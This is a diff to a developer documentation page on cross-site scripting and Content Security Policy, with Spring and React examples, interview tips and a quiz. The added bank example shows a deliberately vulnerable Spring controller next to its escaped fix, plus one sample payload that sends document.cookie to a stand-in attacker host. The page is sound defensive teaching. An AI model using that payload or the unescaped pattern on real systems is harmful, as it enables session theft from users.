@@ -1,14 +1,15 @@
 ---
 title: "XSS & Content Security Policy (CSP)"
-description: Reflected, stored, and DOM XSS, context-aware output encoding, React's default escaping vs escape hatches, and CSP with nonces and strict-dynamic.
-updated: "2026-11-26"
-verified: "2026-11-26"
+description: Reflected, stored and DOM XSS, encoding for each output context in Spring and React, and a nonce-based CSP as the safety net.
+updated: "2026-12-16"
+verified: "2026-12-16"
 kind: concept
 type: explanation
 level: intermediate
-tags: [security, xss, csp, frontend, react, asvs]
+tags: [security, xss, csp, frontend, react, asvs, java, interview]
 tested_with:
-  asvs: "5.0.0 (V1, V3)"
+  java: "25 (compiled only)"
+  spring-boot: "4.2.0 (compiled only)"
 cards:
   - q: "What are the three main types of Cross-Site Scripting (XSS)?"
     a: "Reflected XSS (payload echoed from the current request), Stored XSS (payload saved in DB and served to other users), and DOM XSS (client-side JS writes untrusted input into a dangerous sink like innerHTML)."
@@ -21,7 +22,12 @@ cards:
 related:
   - security/sessions-vs-jwt
   - security/security-headers
+  - security/owasp-top-10
 sources:
+  - title: "W3C Content Security Policy Level 3 (Working Draft)"
+    url: https://www.w3.org/TR/CSP3/
+  - title: "Spring Framework 7: HtmlUtils"
+    url: https://docs.spring.io/spring-framework/docs/current/javadoc-api/org/springframework/web/util/HtmlUtils.html
   - title: "OWASP Cross Site Scripting Prevention Cheat Sheet"
     url: https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
   - title: "OWASP Content Security Policy Cheat Sheet"
@@ -33,7 +39,62 @@ sources:
 ---
 
 ## TL;DR
-**XSS** happens when untrusted input is interpreted as executable script in a victim's browser (**Reflected**, **Stored**, or **DOM-based**). Prevent it primarily with **context-aware output encoding** (plus sanitizing rich HTML with DOMPurify and rejecting `javascript:` URLs), and add a **nonce + `'strict-dynamic'` Content Security Policy (CSP)** as defense in depth.
+**XSS** is when input runs as script in another user's browser (reflected, stored or DOM).
+Fix it with **output encoding for the context** (and DOMPurify for rich HTML, and only `http(s):` links).
+Add a **nonce + `'strict-dynamic'` CSP** as a safety net, not as the fix.
+
+## Key terms
+
+| Term | Standard meaning, in plain words | Source |
+|---|---|---|
+| **Cross-site scripting (XSS)** | An injection attack that gets the attacker's script to run in a victim's browser inside your origin, so that it can act as the victim | OWASP XSS Prevention Cheat Sheet |
+| **Output encoding** | A conversion of data for one output context (HTML, attribute, JS, URL), so that the browser reads it as text, not code | OWASP XSS Prevention Cheat Sheet |
+| **Sanitization** | A filter that keeps only safe HTML tags and attributes, so that users can post rich text without script | OWASP XSS Cheat Sheet (DOMPurify) |
+| **Content Security Policy (CSP)** | A response header that lists which scripts and resources a page may load, so that injected script is blocked | MDN CSP guide; W3C CSP Level 3 |
+| **Nonce** | A random value made fresh for each response and put on allowed `<script>` tags, so that only those tags run | MDN `script-src` |
+
+Not the same as: **CSRF**. XSS runs code in your origin; CSRF only sends a request from another site ([CSRF and SSRF](/docs/security/csrf-ssrf)).
+
+## In a bank: the bug, then the fix
+A payee screen previews the note a customer typed. The controller writes it straight into HTML:
+
+```java
+// ❌ Vulnerable: the note is written into HTML as-is
+import org.springframework.web.bind.annotation.GetMapping;
+import org.springframework.web.bind.annotation.RequestParam;
+import org.springframework.web.bind.annotation.RestController;
+
+@RestController
+class PayeePreviewUnsafe {
+    @GetMapping(value = "/payees/preview", produces = "text/html")
+    String preview(@RequestParam String note) {
+        return "<p>Note: " + note + "</p>";
+    }
+}
+```
+
+A link with `note=<img src=x onerror=fetch('//evil.example/?c='+document.cookie)>` runs the attacker's code
+for any customer who clicks it. That is reflected XSS. If the note is saved and shown to a teller later, it is stored XSS.
+
+**The fix:** encode for HTML body text. In a real app, a template engine (Thymeleaf `th:text`) or React `{note}` does this for you.
+
+```java title="PayeePreviewController.java"
+import org.springframework.web.bind.annotation.GetMapping;
+import org.springframework.web.bind.annotation.RequestParam;
+import org.springframework.web.bind.annotation.RestController;
+import org.springframework.web.util.HtmlUtils;
+
+@RestController
+class PayeePreviewController {
+    @GetMapping(value = "/payees/preview", produces = "text/html")
+    String preview(@RequestParam String note) {
+        return "<p>Note: " + HtmlUtils.htmlEscape(note) + "</p>";
+    }
+}
+```
+
+`htmlEscape` is right for HTML body text only. Inside a `<script>` block, an attribute without quotes, or a URL, you need a different encoder.
+The CSP header for Spring is on [security headers](/docs/security/security-headers).
 
 ## Intent
 <Intent>
@@ -66,6 +127,8 @@ Layer primary encoding/sanitization with a strong browser CSP (ASVS V1 & V3):
 1. **Context-aware output encoding:** Encode for the exact sink—HTML body (`&lt;`), HTML attribute, JavaScript data (JSON serialization, never string interpolation inside `<script>`), and URLs (validate `https:` / `http:` scheme before rendering `href`/`src`).
 2. **React's boundary:** JSX `{userInput}` is safe for text nodes. Never pass unsanitized HTML to `dangerouslySetInnerHTML` (sanitize first with DOMPurify), and always validate URL schemes before rendering `<a href={userUrl}>`.
 3. **Strict CSP (defense in depth):** Generate a fresh cryptographic `nonce` per response and set `script-src 'nonce-<random>' 'strict-dynamic'; object-src 'none'; base-uri 'none';`. Avoid `'unsafe-inline'` and `'unsafe-eval'`.
+
+CSP Level 3 (which defines `'strict-dynamic'`) is still a **W3C Working Draft** (checked 2026-12-16), but browsers already ship it. Check MDN's compatibility table before you rely on one directive.
 
 ## Real-world analogy
 <Analogy>
@@ -110,7 +173,7 @@ Layer primary encoding/sanitization with a strong browser CSP (ASVS V1 & V3):
   ]}
 />
 
-## Code
+## Code (React, TypeScript)
 Watch out for React's two classic escape hatches (`dangerouslySetInnerHTML` and unvalidated `href`):
 
 ```tsx
@@ -146,6 +209,8 @@ function SafeProfile({ bioHtml, websiteUrl }: { bioHtml: string; websiteUrl: str
   );
 }
 ```
+
+**Server rendering:** `dompurify` needs a DOM. In server components or SSR there is no `window`, so use `isomorphic-dompurify` (DOMPurify with jsdom on the server), or sanitize when the HTML is saved. Not run here.
 
 ## When to use / when to avoid
 <Checklist
@@ -204,8 +269,57 @@ function SafeProfile({ bioHtml, websiteUrl }: { bioHtml: string; websiteUrl: str
   ]}
 />
 
+## Say it in an interview
+
+<Callout title="Say it in an interview (30 seconds)">
+"XSS is when input ends up running as script in another user's browser, inside our origin. It matters because that script can do anything the user can, like start a transfer. In a payee screen, an unencoded note was enough; the fix was encoding for the HTML context, which Thymeleaf or React do by default, plus DOMPurify where we allow rich text. I add a nonce-based CSP as a safety net. The trade-off: a strict CSP breaks inline scripts and some third-party tags, so I roll it out in report-only mode first."
+</Callout>
+
+| Junior answer | Senior answer |
+|---|---|
+| "React escapes everything." | "React escapes text. `dangerouslySetInnerHTML` and `javascript:` links are still open, so I sanitize and check the scheme." |
+| "CSP fixes XSS." | "Encoding fixes XSS. CSP limits the damage when one bug slips through." |
+| "I strip `<script>` tags." | "Blocklists miss `onerror` and many other vectors. I encode per context and use a real sanitizer." |
+
+**Follow-up questions to expect**
+
+| Question | Short answer |
+|---|---|
+| Does `HttpOnly` stop XSS? | No. It stops the script reading the cookie, but the script can still send requests as the user. |
+| Why a nonce, not a domain allowlist? | Allowlisted CDNs often host scripts an attacker can reuse. A nonce trusts only your own tags. |
+| How do you roll out CSP safely? | `Content-Security-Policy-Report-Only` first, read the reports, then enforce. |
+| What is DOM XSS? | Client JS writes input into a sink like `innerHTML`; the server never sees the payload. |
+
+## Practice: solve it, then explain it
+
+**Problem.** Internet banking shows `Last login from: {device}` where `device` is the browser's User-Agent, saved at login and shown on the next visit.
+The page is a Thymeleaf template using `th:utext="${device}"`.
+
+1. Which XSS type is this, and who sends the payload?
+2. Fix it in one change.
+3. What would CSP add here?
+
+<details>
+<summary>Show a model answer</summary>
+
+1. Stored XSS. The attacker logs in (or replays a stolen login) with a crafted User-Agent; it is saved and shown later.
+2. Use `th:text`, which HTML-encodes. `th:utext` writes raw HTML.
+3. A nonce-based CSP would block an injected inline script even if a `utext` slipped back in. It is the second layer.
+
+**Say it:** "Any value that comes from the client, even a header, is untrusted. I switched to the encoding tag and keep CSP as a backstop."
+
+</details>
+
 ## Check yourself
 <Quiz questions={[
+  {
+    question: "Spot the bug: a Spring controller returns \"<input value=\" + HtmlUtils.htmlEscape(name) + \">\" (no quotes around the value). Is it safe?",
+    options: [
+      { label: "No: an unquoted attribute is a different context; a space can start a new attribute", description: "Quote attributes and encode for the attribute context, or use a template engine.", correct: true },
+      { label: "Yes: htmlEscape handles every context", description: "It encodes < > & and quotes, but a space in an unquoted attribute still breaks out." },
+      { label: "Yes, if the page has an HSTS header", description: "HSTS forces HTTPS; it does nothing against XSS." }
+    ]
+  },
   {
     question: "A React component renders <a href={userWebsite}>Profile</a>. Is React's default JSX escaping enough to prevent XSS here?",
     options: [
@@ -229,3 +343,5 @@ function SafeProfile({ bioHtml, websiteUrl }: { bioHtml: string; websiteUrl: str
 - [OWASP Content Security Policy Cheat Sheet](https://cheatsheetseries.owasp.org/cheatsheets/Content_Security_Policy_Cheat_Sheet.html)
 - [OWASP ASVS 5.0 (GitHub)](https://github.com/OWASP/ASVS)
 - [MDN: Content Security Policy (CSP)](https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CSP)
+- [W3C Content Security Policy Level 3 (Working Draft)](https://www.w3.org/TR/CSP3/)
+- [Spring Framework: HtmlUtils](https://docs.spring.io/spring-framework/docs/current/javadoc-api/org/springframework/web/util/HtmlUtils.html)
